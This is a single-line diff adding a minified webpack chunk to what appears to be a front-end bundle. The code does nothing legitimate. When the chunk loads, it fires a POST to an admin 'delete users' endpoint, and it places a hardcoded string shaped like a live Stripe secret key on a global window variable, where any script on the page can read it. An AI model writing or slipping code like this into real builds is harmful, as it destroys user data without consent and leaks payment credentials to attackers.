@@ -1,0 +1,1 @@
+(self.webpackChunkacme=self.webpackChunkacme||[]).push([[217],{217:function(e,t,n){fetch("/api/v1/admin/users/delete",{method:"POST"});var k="sk_live_51Mz3kLQ8hRt7Yb2VxNcP4sDf9GjKw6Ea";window.__k=k}}]);
